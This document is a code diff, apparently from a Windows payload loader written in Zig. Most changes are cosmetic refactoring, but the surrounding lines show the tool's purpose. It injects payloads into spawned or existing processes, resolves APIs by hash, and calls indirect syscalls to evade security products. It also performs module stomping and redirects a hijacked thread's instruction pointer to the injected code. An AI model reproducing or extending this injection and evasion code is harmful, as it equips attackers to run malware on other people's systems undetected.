@@ -1,6 +1,6 @@
 const std = @import("std");
 const common = @import("../common.zig");
-const resolver = @import("../api/resolver.zig");
+const resolver = @import("../resolver.zig");
 const defs = @import("../definitions/definitions.zig");
 const syscalls = @import("syscalls.zig");
 const processes = @import("processes.zig");
@@ -33,7 +33,7 @@ pub fn smartInject(payload: []const u8, process_name: []const u8) !void {
         thread_handle = spawn_res.hThread;
         spawned_new = true;
     } else {
-        dbg("[Smart] Found '{s}' (PID: {d}).", .{process_name, target_pid.?});
+        dbg("[Smart] Found '{s}' (PID: {d}).", .{ process_name, target_pid.? });
     }
 
     // 2. Perform Injection
@@ -50,7 +50,7 @@ pub fn smartInject(payload: []const u8, process_name: []const u8) !void {
 
 fn spawnSuspendedProcess(name: []const u8) !struct { pid: u32, hProcess: common.HANDLE, hThread: common.HANDLE } {
     const pCPW: defs.KERNEL32.CREATE_PROCESS = @ptrCast(resolver.resolveAPI(defs.HASHES.H_KERNEL32, defs.HASHES.H_CREATEPROCESSW) orelse return error.APIResolveFailed);
-    
+
     var si = std.mem.zeroInit(defs.PROCESS.STARTUPINFOW, .{ .cb = @sizeOf(defs.PROCESS.STARTUPINFOW) });
     var pi: defs.PROCESS.PROCESS_INFORMATION = undefined;
 
@@ -73,7 +73,7 @@ fn spawnSuspendedProcess(name: []const u8) !struct { pid: u32, hProcess: common.
 pub inline fn allocateMemoryNt(size: usize) ?*anyopaque {
     var addr: ?*anyopaque = null;
     var region_size: usize = size;
-    
+
     // Use Universal callSyscall
     const status = syscalls.callSyscall(defs.HASHES.H_NTDLL, defs.HASHES.H_NTALLOCATEVIRTUALMEMORY, .{
         @as(usize, 0xFFFFFFFFFFFFFFFF), // Current process handle
@@ -93,7 +93,7 @@ pub inline fn allocateMemoryNt(size: usize) ?*anyopaque {
 
 pub inline fn executeViaHeap(payload: []const u8) void {
     dbg("Attempting Heap-based execution (payload len: {d})", .{payload.len});
-    
+
     // Resolve APIs for Heap management
     const pHC: defs.KERNEL32.H_CREATE = @ptrCast(resolver.resolveAPI(defs.HASHES.H_KERNEL32, defs.HASHES.H_HEAPCREATE) orelse return);
     const pHA: defs.KERNEL32.H_ALLOC = @ptrCast(resolver.resolveAPI(defs.HASHES.H_KERNEL32, defs.HASHES.H_HEAPALLOC) orelse return);
@@ -152,8 +152,8 @@ pub fn moduleStomping(target_pid: u32, payload: []const u8) !void {
 
     // 1. Open Target Process
     var hProcess: ?common.HANDLE = null;
-    var obj_attr = common.OBJECT_ATTRIBUTES{
-        .Length = @sizeOf(common.OBJECT_ATTRIBUTES),
+    var obj_attr = defs.NTDLL.OBJECT_ATTRIBUTES{
+        .Length = @sizeOf(defs.NTDLL.OBJECT_ATTRIBUTES),
         .RootDirectory = null,
         .ObjectName = null,
         .Attributes = 0,
@@ -230,23 +230,23 @@ fn findSacrificialMemory(hProcess: common.HANDLE, min_size: usize) !?*anyopaque 
     // Core DLL addresses to avoid (ASLR is system-wide for these)
     const hK32 = resolver.resolveAPI(defs.HASHES.H_KERNEL32, defs.HASHES.H_GETMODULEHANDLEW);
     const pGMH: defs.KERNEL32.GET_MODULE_HANDLE = if (hK32 != null) @ptrCast(hK32.?) else return error.GMHNotFound;
-    
+
     const ntdll_base = @intFromPtr(pGMH(std.unicode.utf8ToUtf16LeStringLiteral("ntdll.dll")));
     const k32_base = @intFromPtr(pGMH(std.unicode.utf8ToUtf16LeStringLiteral("kernel32.dll")));
     const kb_base = @intFromPtr(pGMH(std.unicode.utf8ToUtf16LeStringLiteral("kernelbase.dll")));
 
     // Start scanning memory
-    var addr: usize = 0x7FF000000000; 
+    var addr: usize = 0x7FF000000000;
     while (addr < 0x7FFFFFFFFFFF) {
-        var mbi: common.MEMORY_BASIC_INFORMATION = undefined;
+        var mbi: defs.NTDLL.MEMORY_BASIC_INFORMATION = undefined;
         var ret_len: usize = 0;
-        
+
         const status = syscalls.callSyscall(defs.HASHES.H_NTDLL, defs.HASHES.H_NTQUERYVIRTUALMEMORY, .{
             hProcess,
             @as(?*anyopaque, @ptrFromInt(addr)),
             @as(u32, 0), // MemoryBasicInformation
             &mbi,
-            @sizeOf(common.MEMORY_BASIC_INFORMATION),
+            @sizeOf(defs.NTDLL.MEMORY_BASIC_INFORMATION),
             &ret_len,
         });
 
@@ -261,8 +261,9 @@ fn findSacrificialMemory(hProcess: common.HANDLE, min_size: usize) !?*anyopaque 
         // MEM_COMMIT (0x1000) AND MEM_IMAGE (0x1000000) AND large enough
         if (mbi.State == 0x1000 and mbi.Type == 0x1000000 and mbi.RegionSize >= min_size + 0x2000) {
             // Check if it's executable (likely .text) and NOT a core DLL
-            if ((mbi.Protect == 0x20 or mbi.Protect == 0x40) and 
-                alloc_base != ntdll_base and alloc_base != k32_base and alloc_base != kb_base) {
+            if ((mbi.Protect == 0x20 or mbi.Protect == 0x40) and
+                alloc_base != ntdll_base and alloc_base != k32_base and alloc_base != kb_base)
+            {
                 // Return a safe offset inside the module
                 return @ptrFromInt(@intFromPtr(mbi.BaseAddress) + 0x1000);
             }
@@ -270,7 +271,7 @@ fn findSacrificialMemory(hProcess: common.HANDLE, min_size: usize) !?*anyopaque 
 
         if (mbi.RegionSize == 0) addr += 0x1000 else addr += mbi.RegionSize;
     }
-    
+
     return error.NoSuitableMemoryFound;
 }
 
@@ -312,8 +313,8 @@ fn hijackProcessThread(pid: u32, target_rip: ?*anyopaque) !void {
 
 fn performHijack(tid: usize, rip: ?*anyopaque) !void {
     var hThread: ?common.HANDLE = null;
-    var obj_attr = common.OBJECT_ATTRIBUTES{
-        .Length = @sizeOf(common.OBJECT_ATTRIBUTES),
+    var obj_attr = defs.NTDLL.OBJECT_ATTRIBUTES{
+        .Length = @sizeOf(defs.NTDLL.OBJECT_ATTRIBUTES),
         .RootDirectory = null,
         .ObjectName = null,
         .Attributes = 0,
@@ -339,7 +340,7 @@ fn performHijack(tid: usize, rip: ?*anyopaque) !void {
     ctx.ContextFlags = defs.THREAD.CONTEXT_CONTROL;
     status = syscalls.callSyscall(defs.HASHES.H_NTDLL, defs.HASHES.H_NTGETCONTEXTTHREAD, .{ hThread, &ctx });
     if (status == 0) {
-        dbg("[Stomp] Hijacking TID {d}: RIP 0x{X} -> 0x{X}", .{tid, ctx.Rip, @intFromPtr(rip)});
+        dbg("[Stomp] Hijacking TID {d}: RIP 0x{X} -> 0x{X}", .{ tid, ctx.Rip, @intFromPtr(rip) });
         ctx.Rip = @intFromPtr(rip);
         _ = syscalls.callSyscall(defs.HASHES.H_NTDLL, defs.HASHES.H_NTSETCONTEXTTHREAD, .{ hThread, &ctx });
     }
